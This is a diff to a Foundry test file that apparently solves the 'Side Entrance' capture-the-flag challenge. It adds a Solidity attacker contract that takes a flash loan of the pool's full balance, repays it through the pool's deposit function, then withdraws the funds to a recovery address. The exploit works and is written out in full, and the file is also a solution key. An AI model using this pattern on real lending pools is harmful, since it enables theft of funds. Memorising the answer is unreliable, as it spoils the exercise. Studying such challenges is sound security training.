@@ -45,8 +45,9 @@ contract SideEntranceChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_sideEntrance() public checkSolvedByPlayer {
-        
-    }
+    SideEntranceAttacker attacker = new SideEntranceAttacker(pool, payable(recovery));
+    attacker.attack();
+}
 
     /**
      * CHECKS SUCCESS CONDITIONS - DO NOT TOUCH
@@ -55,4 +56,27 @@ contract SideEntranceChallenge is Test {
         assertEq(address(pool).balance, 0, "Pool still has ETH");
         assertEq(recovery.balance, ETHER_IN_POOL, "Not enough ETH in recovery account");
     }
+}
+
+contract SideEntranceAttacker {
+    SideEntranceLenderPool private immutable pool;
+    address payable private immutable recovery;
+
+    constructor(SideEntranceLenderPool _pool, address payable _recovery) {
+        pool = _pool;
+        recovery = _recovery;
+    }
+
+    function attack() external {
+        uint256 amount = address(pool).balance;
+        pool.flashLoan(amount);
+        pool.withdraw();
+        recovery.transfer(address(this).balance);
+    }
+
+    function execute() external payable {
+        pool.deposit{value: msg.value}();
+    }
+
+    receive() external payable {}
 }
